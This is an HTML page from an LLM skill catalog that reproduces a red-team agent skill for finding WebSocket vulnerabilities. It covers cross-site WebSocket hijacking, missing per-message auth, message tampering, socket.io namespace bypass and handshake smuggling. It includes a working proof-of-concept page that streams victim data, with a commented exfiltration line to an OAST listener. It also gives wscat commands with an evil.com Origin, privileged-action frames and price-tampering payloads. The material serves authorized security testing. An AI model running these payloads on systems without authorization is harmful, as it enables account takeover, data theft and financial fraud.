@@ -1,0 +1,188 @@
+<!doctype html>
+<html lang="zh-CN" data-type="software">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=5, user-scalable=yes, viewport-fit=cover">
+<meta name="description" content="Hunt WebSocket vulnerabilities — Cross-Site WebSocket Hijacking (CSWSH), missing/weak Origin validation on the WS handshake, no per-message authentication, message tampering, socket.io namespace/room authorization bypass">
+<meta name="theme-color" content="#f8fafb">
+<meta name="page-type" content="software">
+<meta name="site-kind" content="software">
+<title>HUNT-WEBSOCKET — WebSocket Security · 大模型技能合集</title>
+<link rel="stylesheet" href="../../assets/styles.css?v=9c14ac647d46">
+<link rel="icon" href="../../assets/favicon.png" type="image/png">
+<script defer src="../../assets/app.js?v=c4c67a4ad2ea"></script>
+</head>
+<body data-page="">
+<a class="skip" href="#main">跳到主要内容</a>
+<header class="topbar"><div class="wrap header-inner">
+<a class="brand" href="../../"><span class="logo" aria-hidden="true"><i></i></span>大模型技能合集</a>
+<nav class="site-nav" aria-label="主导航"><a href="../../">本周精选</a><a href="../../catalog/">技能库</a><a href="../../guide/">使用方法</a></nav>
+</div></header>
+<main id="main"><p id="copy-status" class="sr-only" aria-live="polite"></p>
+<div class="wrap narrow content-page">
+<a class="back" href="../../catalog/?repo=uphiago%2Frecon-skills">浏览同仓库技能</a>
+<section class="detail-head">
+<h1>HUNT-WEBSOCKET — WebSocket Security</h1>
+<p class="lede">Hunt WebSocket vulnerabilities — Cross-Site WebSocket Hijacking (CSWSH), missing/weak Origin validation on the WS handshake, no per-message authentication, message tampering, socket.io namespace/room authorization bypass</p>
+
+<div class="detail-actions"><button class="button button-primary" type="button" data-copy-skill-url="https://jiarus.github.io/llm-skill-room/skills/github-hunt-websocket-7f5c89794e/" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制给 AI</button><a class="button button-outline" download href="../../downloads/github-hunt-websocket-7f5c89794e-fd7e2e8105e8.zip">下载技能包</a><button class="copy-link" type="button" data-copy-skill-url="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-websocket/SKILL.md" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制 GitHub 原文指令</button></div>
+
+</section>
+<section class="panel detail-trend"><div class="pick-chart star-chart-detail" data-star-history="uphiago/recon-skills" data-star-count="1414" data-chart-mode="detail">
+<header class="star-chart-head"><div><h2>星标增长趋势</h2><p data-period-growth>近 30 周累计新增 Star</p></div><p class="star-chart-current"><span>当前 Star</span><strong data-current-stars>1,414</strong></p></header><svg viewBox="0 0 760 300" role="img" aria-label="uphiago/recon-skills GitHub 星标增长曲线">
+<defs><linearGradient id="star-area-f171b433" x1="0" y1="0" x2="0" y2="1"><stop offset="0%" stop-color="#4d9285" stop-opacity=".22"/><stop offset="100%" stop-color="#4d9285" stop-opacity="0"/></linearGradient></defs>
+<path class="pick-chart-track" d="M78 238H742"/>
+</svg></div></section>
+<section class="panel skill-docs" aria-labelledby="skill-docs-title">
+<header><div><p class="eyebrow">原作者说明</p><h2 id="skill-docs-title">技能详细说明</h2></div><a href="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-websocket/SKILL.md" target="_blank" rel="noopener">查看作者原文 ↗</a></header>
+<div class="skill-doc-body"><h4>When to Use</h4><ul><li>Target has WebSocket endpoints (ws:// or wss://), socket.io / SignalR / Phoenix Channels, real-time features, chat, live dashboards, notifications.</li><li>Trading platforms.</li></ul><h4>Prerequisites</h4><ul><li>Explicit authorization, target boundaries, and rate limits for the target.</li><li>Tooling: <code>curl</code>, <code>nmap</code>.</li><li>A writable evidence directory: <code>export OUTPUT_DIR=&quot;${OUTPUT_DIR:-./output}&quot; &amp;&amp; mkdir -p &quot;$OUTPUT_DIR&quot;</code>.</li><li>For any state-changing step (writes, uploads, credential attempts), obtain explicit confirmation immediately before the command.</li></ul><h4>How to Run</h4><pre><code class="language-bash"># Set once per engagement; every step below uses these.
+TARGET=&quot;example.com&quot;   # or the engagement target
+export OUTPUT_DIR=&quot;${OUTPUT_DIR:-./output}&quot;
+
+# Grep JS for WS connections (handshake URLs, socket.io clients)
+grep -rE &quot;new WebSocket|io\(|io\.connect|socket\.io|new SockJS|signalr|Phoenix\.Socket|wss?://&quot; \
+  recon/$TARGET/ --include=&quot;*.js&quot; 2&gt;/dev/null | \
+  grep -oE &quot;(wss?://[^&#x27;\&quot;]+|/[a-zA-Z0-9/_.-]*socket[^&#x27;\&quot;]*|/signalr[^&#x27;\&quot;]*|/cable\b)&quot; | sort -u
+
+# Crawl URLs for realtime hints
+grep -iE &quot;socket|/ws\b|websocket|stream|realtime|live|chat|events|/cable|/signalr|notifications&quot; \
+  recon/$TARGET/urls.txt | sort -u
+
+# Probe handshake (101 = upgrade supported)
+curl --max-time 30 --connect-timeout 10 -sI -o /dev/null -w &quot;%{http_code}\n&quot; \
+  -H &quot;Connection: Upgrade&quot; -H &quot;Upgrade: websocket&quot; \
+  -H &quot;Sec-WebSocket-Version: 13&quot; \
+  -H &quot;Sec-WebSocket-Key: $(head -c16 /dev/urandom | base64)&quot; \
+  &quot;https://$TARGET/&quot;</code></pre><h4>Procedure</h4><p>The phases below are the procedure. Keep each probe bounded (<code>--max-time</code>), record evidence beneath <code>OUTPUT_DIR</code>, and stop at the stop-conditions listed in Pitfalls.</p><h4>Crown Jewel Targets</h4><p>CSWSH (Cross-Site WebSocket Hijacking) with a cookie-authenticated handshake and no CSRF/per-connection token = High–Critical (real-time exfil of any logged-in victim&#x27;s data).</p><p><strong>Highest-value chains:</strong></p><ul><li><strong>CSWSH → data exfil / ATO</strong> — handshake authenticates via ambient cookie, no CSRF token, Origin not enforced → attacker page opens WS as the victim and streams their messages/PII/tokens. If the stream carries a session/refresh/CSRF token, this escalates to ATO.</li><li><strong>No per-message auth</strong> — HTTP/handshake auth present but individual WS frames are not re-authorized → privileged messages accepted (<code>deleteUser</code>, <code>getSecretConfig</code>).</li><li><strong>Message tampering</strong> — modify in-flight frames (price, qty, userId, amount) in trading/game/checkout apps → financial fraud.</li><li><strong>socket.io namespace / room authz bypass</strong> — connect to a privileged namespace or join another user&#x27;s room without a permission check → cross-tenant real-time exfil.</li><li><strong>Handshake-layer Upgrade smuggling</strong> — a malformed <code>Upgrade</code>/<code>Connection</code>/<code>Sec-WebSocket-*</code> handshake makes the front proxy and origin disagree on whether an upgrade occurred → request-smuggling tunnel.</li></ul><hr><h4>Grounding — Reference Cases (read before hunting)</h4><p>These are public, verifiable references. Use them to calibrate what a <em>real</em> WS finding looks like and how it was proven. Do not invent additional report IDs or payouts.</p><p>|</p><h3>| Source / ID | Class | Lesson |</h3><p>|---|-------------|-------|--------| | 1 | PortSwigger Web Security Academy — &quot;Cross-site WebSocket hijacking&quot; (research + labs) | CSWSH | Canonical CSWSH model: cookie-auth handshake + no CSRF token + missing Origin check → attacker reads/sends as victim. The authoritative methodology. | | 2 | Christian Schneider — &quot;Cross-Site WebSocket Hijacking (CSWSH)&quot; (original disclosure/write-up, 2013) | CSWSH | First public CSWSH technique: cookie-auth handshake + no Origin enforcement; PoC must prove victim-data receipt in the attacker browser, not just a 101. | | 3 | Coda CSWSH (referenced in this repo&#x27;s hunt-csrf set) | CSWSH | Real-time collab apps commonly authenticate the socket purely via cookie; Origin allow-listing was the missing control. | | 4 | CVE-2020-7662 — <code>websocket-extensions</code> (Node) ReDoS | DoS | A crafted <code>Sec-WebSocket-Extensions</code> header triggers catastrophic backtracking — handshake header is an attack surface, not just frames. | | 5 | CVE-2024-37890 — <code>ws</code> (Node) DoS | DoS | Many handshake request headers exhaust the server; confirms the handshake itself is parser-attackable pre-frames. | | 6 | Outdated <code>socket.io</code> / Engine.IO stacks | socket.io | Motivates the version-fingerprint step in Phase 7 — fingerprint the version, then check that release&#x27;s known advisories. |</p><blockquote><p>Only the four CVEs above are asserted with exact IDs because they are verifiable. For any case where you are not certain of the exact identifier, describe the technique with <strong>no</strong> citation — a wrong CVE is worse than none.</p></blockquote><hr><h4>Phase 1 — Discover WebSocket Endpoints</h4><pre><code class="language-bash"># Grep JS for WS connections (handshake URLs, socket.io clients)
+grep -rE &quot;new WebSocket|io\(|io\.connect|socket\.io|new SockJS|signalr|Phoenix\.Socket|wss?://&quot; \
+  recon/$TARGET/ --include=&quot;*.js&quot; 2&gt;/dev/null | \
+  grep -oE &quot;(wss?://[^&#x27;\&quot;]+|/[a-zA-Z0-9/_.-]*socket[^&#x27;\&quot;]*|/signalr[^&#x27;\&quot;]*|/cable\b)&quot; | sort -u
+
+# Crawl URLs for realtime hints
+grep -iE &quot;socket|/ws\b|websocket|stream|realtime|live|chat|events|/cable|/signalr|notifications&quot; \
+  recon/$TARGET/urls.txt | sort -u
+
+# Probe handshake (101 = upgrade supported)
+curl --max-time 30 --connect-timeout 10 -sI -o /dev/null -w &quot;%{http_code}\n&quot; \
+  -H &quot;Connection: Upgrade&quot; -H &quot;Upgrade: websocket&quot; \
+  -H &quot;Sec-WebSocket-Version: 13&quot; \
+  -H &quot;Sec-WebSocket-Key: $(head -c16 /dev/urandom | base64)&quot; \
+  &quot;https://$TARGET/ws&quot;
+
+# socket.io polling handshake leaks version + sid
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/socket.io/?EIO=4&amp;transport=polling&quot; | head -c 300; echo
+
+# Non-standard WS ports
+nmap -sV -p 80,443,3000,3001,8080,8443,8888,9000 $TARGET 2&gt;/dev/null | grep open</code></pre><p>In Burp Pro, use <code>get_proxy_websocket_history</code> (and the WebSockets tab) after browsing the app to enumerate live sockets, message schemas, and which frames carry auth-sensitive data.</p><hr><h4>Phase 2 — CSWSH (Cross-Site WebSocket Hijacking)</h4><p>CSWSH requires THREE conditions together: (a) the handshake authenticates via an <strong>ambient credential</strong> (cookie sent automatically), (b) there is <strong>no unpredictable per-connection token</strong> in the handshake (no CSRF token / no token in URL/body), and (c) the server <strong>does not enforce Origin</strong>. Missing any one breaks the attack.</p><pre><code class="language-bash"># Step 1 — Confirm handshake auth model in DevTools → Network → WS → Headers.
+#   Look for: Cookie: session=...  AND  the ABSENCE of any per-request token
+#   (no ?token=, no Sec-WebSocket-Protocol carrying a bearer, no body nonce).
+#   If a unique token rides the handshake, CSWSH is NOT exploitable cross-site.
+
+# Step 2 — Probe Origin enforcement (this is a SIGNAL, not a confirmation)
+wscat -c &quot;wss://$TARGET/ws&quot; \
+  --header &quot;Origin: https://evil.com&quot; \
+  --header &quot;Cookie: session=YOUR_SESSION&quot;
+# A 101 from a foreign Origin only proves the handshake opened.
+# It does NOT confirm CSWSH — the server may still validate Origin at the
+# message layer, refuse to stream authenticated data, or require a token
+# in the first app-level frame. Treat 101 as &quot;candidate&quot;, move to Step 3.</code></pre><pre><code class="language-html">&lt;!-- Step 3 — Real PoC: host on attacker origin, open while a SEPARATE victim
+     account is logged into TARGET in the same browser. The bug is only
+     confirmed if attacker JS RECEIVES the victim&#x27;s data (or successfully
+     sends a privileged frame). Cross-origin JS cannot set Origin/Cookie —
+     the browser does, which is exactly the threat model. --&gt;
+&lt;html&gt;&lt;body&gt;&lt;pre id=&quot;out&quot;&gt;&lt;/pre&gt;&lt;script&gt;
+var marker = &quot;CSWSH-&quot; + Math.random().toString(36).slice(2);   // unique per run
+var ws = new WebSocket(&quot;wss://TARGET/ws&quot;);                     // attacker cannot forge Origin
+ws.onopen = () =&gt; {
+  log(&quot;[+] 101 opened from attacker origin&quot;);
+  ws.send(JSON.stringify({type:&quot;subscribe&quot;, channel:&quot;user_notifications&quot;, _m:marker}));
+};
+ws.onmessage = e =&gt; {
+  log(&quot;VICTIM-DATA: &quot; + e.data);
+  // Exfil PROOF to your Collaborator/listener so receipt is logged out-of-band:
+  // navigator.sendBeacon(&quot;https://&lt;collab-id&gt;.oastify.com/cswsh?d=&quot; + encodeURIComponent(e.data));
+};
+ws.onerror = e =&gt; log(&quot;ERR (likely Origin/auth rejected at message layer)&quot;);
+function log(s){document.getElementById(&quot;out&quot;).textContent += s + &quot;\n&quot;;}
+&lt;/script&gt;&lt;/body&gt;&lt;/html&gt;</code></pre><p><strong>False-positive killers:</strong></p><ul><li>A completed <code>101</code> from <code>Origin: evil.com</code> is NOT a finding. Many servers accept the upgrade and then send nothing, or close on the first authenticated frame.</li><li>Verify the data you receive belongs to a <strong>different account</strong> than the attacker, using a unique marker / distinct victim PII you planted in account B.</li><li>Exfil the received payload to <strong>Burp Collaborator / an OAST listener</strong> so receipt is recorded out-of-band — this is your impact proof for the report.</li><li>If a per-connection token rides the handshake (in the URL, a sub-protocol, or the first frame), CSWSH is <strong>not</strong> cross-site exploitable; downgrade or drop.</li></ul><hr><h4>Phase 3 — Missing / Weak Authentication on WS Messages</h4><p>Handshake auth ≠ per-message auth. Apps often authenticate the socket once, then trust every subsequent frame.</p><pre><code class="language-bash"># No cookie at all — does the server process app frames?
+wscat -c &quot;wss://$TARGET/ws&quot;
+# &gt; {&quot;type&quot;:&quot;getUserData&quot;,&quot;userId&quot;:1}
+# &gt; {&quot;type&quot;:&quot;getAdminPanel&quot;}
+
+# Low-priv session sending high-priv actions
+wscat -c &quot;wss://$TARGET/ws&quot; --header &quot;Cookie: session=LOW_PRIV_SESSION&quot;
+# &gt; {&quot;action&quot;:&quot;deleteUser&quot;,&quot;userId&quot;:999}
+# &gt; {&quot;action&quot;:&quot;getSecretConfig&quot;}</code></pre><p><strong>Validate:</strong> the privileged action must produce a real effect (a deleted test user, returned secret config, a state change visible via a second channel) — a frame that is <em>accepted and silently ignored</em> is not a finding. Re-run as an unauthenticated client to confirm the action is not simply broadcast to everyone harmlessly.</p><hr><h4>Phase 4 — Message Tampering (Financial / Game / Checkout)</h4><pre><code class="language-bash"># Intercept + edit in Burp (Proxy → WebSockets history → right-click → Send to
+# Repeater, or edit-and-forward). Try server-trusted client values:
+#   {&quot;price&quot;:100}      -&gt; {&quot;price&quot;:0.01}
+#   {&quot;amount&quot;:1}       -&gt; {&quot;amount&quot;:9999}
+#   {&quot;userId&quot;:123}     -&gt; {&quot;userId&quot;:1}        # impersonate admin
+#   {&quot;orderTotal&quot;:...} -&gt; recompute downstream?
+
+# wscat replay of a tampered frame
+wscat -c &quot;wss://$TARGET/trade&quot; --header &quot;Cookie: session=SESSION&quot;
+# &gt; {&quot;action&quot;:&quot;buy&quot;,&quot;amount&quot;:1,&quot;price&quot;:0.01}</code></pre><p><strong>Validate:</strong> the tampered value must persist server-side — confirm via the REST/order API or a fresh socket that the order/balance/price actually reflects the manipulation. Many UIs echo your own frame back optimistically; that echo is NOT proof. Demonstrate financial/state impact, ideally on a sandbox/test instrument.</p><hr><h4>Phase 5 — socket.io / SignalR / Phoenix Namespace &amp; Room Authz Bypass</h4><p>Engine.IO/socket.io is a protocol layered over the raw WebSocket. Packet prefixes (Engine.IO <code>4</code>=MESSAGE wrapping socket.io <code>0</code>=CONNECT, <code>1</code>=DISCONNECT, <code>2</code>=EVENT) carry namespace/room intent. Authorization must be checked when joining; often it isn&#x27;t.</p><pre><code class="language-bash"># 1) Open the raw socket.io WebSocket (Engine.IO v4)
+wscat -c &quot;wss://$TARGET/socket.io/?EIO=4&amp;transport=websocket&quot; \
+  --header &quot;Cookie: session=YOUR_SESSION&quot;
+
+# 2) Respond to the server&#x27;s Engine.IO OPEN (&#x27;0{...}&#x27;) so the connection lives,
+#    then CONNECT to a namespace with a socket.io CONNECT packet.
+#    CORRECT packet to join the /admin namespace:  40/admin,
+#       4 = Engine.IO MESSAGE,  0 = socket.io CONNECT,  /admin, = namespace
+#    (NOT a ?nsp= query param — see Phase 7. NOT 42 — 42 is MESSAGE+EVENT.)
+# &gt; 40/admin,
+#    Server replies 40/admin,{&quot;sid&quot;:&quot;...&quot;} on success, or 44/admin,{...} (error)
+#    on rejection. A 40 success to a privileged namespace as a low/no-priv
+#    user is the bug.
+
+# 3) Once in a namespace, emit an EVENT (42) to join another user&#x27;s room:
+# &gt; 42/admin,[&quot;join&quot;,{&quot;room&quot;:&quot;user_999_private&quot;}]
+# &gt; 42[&quot;subscribe&quot;,{&quot;channel&quot;:&quot;admin_events&quot;}]      # root namespace
+#    Watch for 42 EVENT frames carrying ANOTHER user&#x27;s data.</code></pre><p><strong>Validate:</strong> distinguish <em>connected to namespace</em> from <em>received privileged data</em>. The finding is confirmed only when you receive <code>42</code> event frames containing data belonging to a different tenant/user, or a privileged emit produces a verifiable server-side effect. A <code>40/admin</code> ack with no subsequent data may just be an open-but-empty namespace.</p><blockquote><p>SignalR analogue: negotiate at <code>/&lt;hub&gt;/negotiate</code>, then connect and <code>Invoke</code>/<code>Send</code> hub methods — test method-level authorization. Phoenix Channels: <code>phx_join</code> to <code>topic:subtopic</code> and check whether the server&#x27;s <code>join/3</code> authorizes the topic.</p></blockquote><hr><h4>Phase 6 — Handshake-Layer Upgrade Smuggling (NOT frame smuggling)</h4><p>Important: once a WebSocket is established, your payloads are wrapped in WS frames and are <strong>never re-parsed as HTTP</strong> by the proxy. Typing <code>GET /admin HTTP/1.1</code> into an open <code>wscat</code> session does nothing. WebSocket-related smuggling lives at the <strong>handshake</strong>, before any frames exist.</p><p>The real technique: send a WebSocket Upgrade request that the <strong>front proxy</strong> and the <strong>origin</strong> interpret differently — e.g. a bad <code>Sec-WebSocket-Version</code> that makes the origin reply <code>426 Upgrade Required</code> (or <code>400</code>) while the proxy has already decided the connection is &quot;upgraded&quot; and stops parsing HTTP. The proxy then tunnels subsequent bytes straight to the origin as an opaque stream, letting you smuggle arbitrary HTTP requests past front-end controls (WAF/authz).</p><pre><code class="language-bash"># Detection is HTTP-layer, not frame-layer. Use Burp Repeater / send_http1_request
+# and toggle ONE handshake variable at a time, comparing front-vs-origin behavior:
+
+#  A) Valid-looking upgrade but unsupported version:
+#     Upgrade: websocket
+#     Connection: Upgrade
+#     Sec-WebSocket-Version: 777          &lt;- origin should 426; does the proxy still tunnel?
+#     Sec-WebSocket-Key: &lt;16-byte base64&gt;
+
+#  B) Upgrade header present but Connection: keep-alive (mismatch)
+#  C) Smuggled second request body after a &quot;successful&quot; 101, then send a normal
+#     follow-up request on the same connection and watch for a desynced response.</code></pre><p>Drive this with Burp Pro&#x27;s <strong>HTTP Request Smuggler</strong> extension (it has WebSocket-upgrade test cases) rather than by hand. <strong>Validate</strong> exactly like classic smuggling: prove desync via a timing/differential probe AND show real impact (reach an internal/forbidden path, poison a cached response, or capture another user&#x27;s request) — confirmed against <strong>Burp Collaborator / OAST</strong>, never on a single ambiguous response.</p><hr><h4>Phase 7 — socket.io / Engine.IO Specifics</h4><pre><code class="language-bash"># Version + initial sid (handshake JSON after the leading Engine.IO digit)
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/socket.io/?EIO=4&amp;transport=polling&quot; | head -c 300; echo
+# Old/EOL socket.io stacks have known issues — fingerprint the version, then check that release&#x27;s advisories;
+# fingerprint the client lib version from JS bundles too.
+
+# Namespace selection is a PROTOCOL message, not a URL param.
+#   WRONG:  wscat -c &quot;wss://$TARGET/socket.io/?EIO=4&amp;transport=websocket&amp;nsp=/admin&quot;
+#           ^ `nsp` is NOT a recognized socket.io query param. It is silently
+#             ignored and you connect to the ROOT namespace &quot;/&quot;. You will believe
+#             you tested /admin when you did not.
+#   RIGHT:  open the socket, then send the CONNECT packet  40/admin,  (Phase 5).
+
+# Forged/replayed sid against the polling transport (session fixation / hijack probe)
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/socket.io/?EIO=4&amp;transport=polling&amp;sid=FAKE_OR_VICTIM_SID&quot;
+#   400 &quot;Session ID unknown&quot; = good. A 200 that resumes another sid&#x27;s stream = bug.</code></pre><hr><h4>Tools</h4><pre><code class="language-bash">npm install -g wscat                 # CLI WS client (raw + socket.io)
+brew install websocat                # alt client; supports text/binary + autoreconnect
+# Burp Suite Pro: WebSockets history (intercept/edit/replay), HTTP Request
+#   Smuggler extension (handshake-upgrade smuggling), Collaborator for OAST proof.
+# Burp MCP: get_proxy_websocket_history / get_proxy_websocket_history_regex to
+#   enumerate frames; generate_collaborator_payload + get_collaborator_interactions
+#   to prove out-of-band receipt from a CSWSH/smuggling PoC.</code></pre><hr><h4>Chain Table</h4><div class="markdown-table-wrap"><table><thead><tr><th scope="col" style="text-align:left">WS finding</th><th scope="col" style="text-align:left">Chain to</th><th scope="col" style="text-align:left">Impact</th></tr></thead><tbody><tr><td style="text-align:left">CSWSH + token in stream</td><td style="text-align:left">Steal session/refresh/CSRF token from victim frames</td><td style="text-align:left">ATO (Critical)</td></tr><tr><td style="text-align:left">CSWSH confirmed</td><td style="text-align:left">Subscribe to victim channels, exfil to OAST</td><td style="text-align:left">Real-time data theft (High)</td></tr><tr><td style="text-align:left">No per-message auth</td><td style="text-align:left">Send admin/privileged frames</td><td style="text-align:left">Privilege escalation (Critical)</td></tr><tr><td style="text-align:left">Message tampering</td><td style="text-align:left">Modify price/amount/userId, confirm server-side</td><td style="text-align:left">Financial fraud (Critical)</td></tr><tr><td style="text-align:left">Namespace/room authz bypass</td><td style="text-align:left">Join other tenant&#x27;s room, read <code>42</code> events</td><td style="text-align:left">Cross-tenant exfil (High)</td></tr><tr><td style="text-align:left">Handshake Upgrade smuggling</td><td style="text-align:left">Tunnel HTTP past WAF/authz, OAST-confirmed</td><td style="text-align:left">Smuggling → SSRF/cache poison (High–Critical)</td></tr></tbody></table></div><hr><h4>Validation (mandatory before reporting)</h4><ul><li>✅ <strong>CSWSH:</strong> attacker-origin PoC HTML, opened with a <em>different</em> victim account logged in, must <strong>receive that victim&#x27;s data</strong> (verified by a unique planted marker / distinct PII) and exfil it to <strong>Collaborator/OAST</strong>. A bare <code>101</code> from a foreign Origin is NOT a finding.</li><li>✅ <strong>No per-message auth:</strong> privileged frame produces a <strong>verifiable server-side effect</strong> (state change confirmed via a second channel / REST API), not merely &quot;accepted&quot;.</li><li>✅ <strong>Message tampering:</strong> tampered value <strong>persists server-side</strong> (confirmed via order/balance API), not just echoed in the UI.</li><li>✅ <strong>Namespace/room bypass:</strong> received <strong><code>42</code> event frames with another user&#x27;s data</strong>, not just a <code>40</code> namespace ack.</li><li>✅ <strong>Upgrade smuggling:</strong> desync proven by timing/differential probe <strong>and</strong> real-world impact, <strong>OAST-confirmed</strong>. No single-response guesses.</li><li>❌ Reject: a 101 alone, an accepted-but-ignored frame, a self-echoed message, a connected-but-empty namespace, or any &quot;confirmed&quot; claim lacking out-of-band/cross-account proof.</li></ul><p><strong>Severity:</strong></p><ul><li>CSWSH leaking session/refresh token → ATO: <strong>Critical</strong></li><li>CSWSH → real-time session-data theft: <strong>High</strong></li><li>No auth on admin/privileged WS actions: <strong>Critical</strong></li><li>Financial message tampering (server-confirmed): <strong>Critical</strong></li><li>Namespace/room subscription bypass (cross-tenant): <strong>High</strong></li></ul><h4>Pitfalls</h4><ul><li><strong>WebSocket without auth</strong> — if the WebSocket endpoint doesn&#x27;t require auth tokens, anyone can connect. Test post-connection auth requirements.</li><li><strong>ws:// instead of wss://</strong> — plaintext WebSocket on public services allows MITM. This is Medium if the WebSocket carries sensitive data.</li><li><strong>WebSocket CSWSH</strong> — Cross-Site WebSocket Hijacking: if the WebSocket handshake doesn&#x27;t validate Origin, an attacker&#x27;s page can open a WebSocket. Test with <code>Origin: evil.com</code>.</li><li><strong>WebSocket message injection</strong> — injecting into WebSocket messages that are reflected to other users is stored XSS via WebSocket.</li></ul><hr><h4>Verification</h4><ul><li>The handshake returns 101 with <code>Upgrade: websocket</code> and a valid <code>Sec-WebSocket-Accept</code> hash.</li><li>A data-frame round-trip proves the channel; CSWSH additionally requires the server to accept an attacker <code>Origin</code> while carrying the victim cookie.</li><li>The handshake and frame exchange are recorded beneath <code>${OUTPUT_DIR:-./output}</code>.</li></ul><hr><h4>Related Skills</h4><ul><li><strong><code>hunt-csrf</code></strong> — CSWSH is structurally a CSRF + WebSocket upgrade combo. Chain primitive: handshake authenticates via ambient cookie + no CSRF token + missing Origin check → attacker-origin page opens WS as victim and streams messages → same impact model as CSRF (state change without consent) but bidirectional.</li><li><strong><code>hunt-http-smuggling</code></strong> — Handshake-layer Upgrade smuggling (malformed Upgrade/Connection headers) makes front proxy and origin disagree on whether an upgrade occurred. Chain primitive: smuggling tunnel through WAF → internal endpoint access or cache poisoning.</li><li><strong><code>hunt-ssrf</code></strong> — WebSocket endpoints that accept URL params or connection-target overrides are SSRF surfaces. Chain primitive: WS client connects to wss://target/ws?proxy=attacker-host → server-side proxy follows → cloud metadata on 169.254.169.254.</li><li><strong><code>hunt-session</code></strong> — WebSocket connections that don&#x27;t re-validate session on reconnection create persistence bugs. Chain primitive: stolen session cookie replayed on new WS connection → reconnection inherits all subscribed channels without re-auth.</li><li><strong><code>hunt-tls-network</code></strong> — WebSocket connections over wss:// vs ws:// (plaintext) determine whether PII in frames is readable on the wire. Chain primitive: ws:// on non-standard port → TLS downgrade → credential interception.</li><li><strong><code>security-arsenal</code></strong> — Reach for the WebSocket CSWSH PoC template, socket.io/signalr namespace discovery payloads, and the WS message tampering frame construction guide.</li><li><strong><code>triage-validation</code></strong> — Apply the OOB-Or-It-Didn&#x27;t-Happen Gate: CSWSH is only confirmed when attacker-origin JS actually receives victim data (verified by unique marker / distinct PII) and exfils it to a Collaborator listener. A bare 101 from a foreign Origin is not a finding.</li></ul></div>
+</section>
+<details class="panel source-panel" id="skill-source">
+<summary>技能来源</summary>
+<dl class="metadata"><dt>来源仓库</dt><dd><a href="https://github.com/uphiago/recon-skills/tree/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-websocket">uphiago/recon-skills</a></dd>
+<dt>技能名称</dt><dd><code>hunt-websocket</code></dd>
+<dt>源版本</dt><dd><code>fd7e2e8105e8</code></dd>
+<dt>许可</dt><dd>MIT</dd></dl>
+<details><summary>查看文件校验值</summary><code class="checksum">SHA-256 9714a43b934e6e3398eb1a1cbb2f4b9c288f694aff082ac83f4fa9906fbba3f8</code></details>
+</details></div></main>
+<footer class="footer"><div class="wrap footer-inner">
+<span>大模型技能合集</span>
+<div class="footer-links"><a href="../../trending/">热门榜</a><a href="https://github.com/jiarus/llm-skill-room">源码</a></div>
+</div></footer>
+
+
+</body></html>
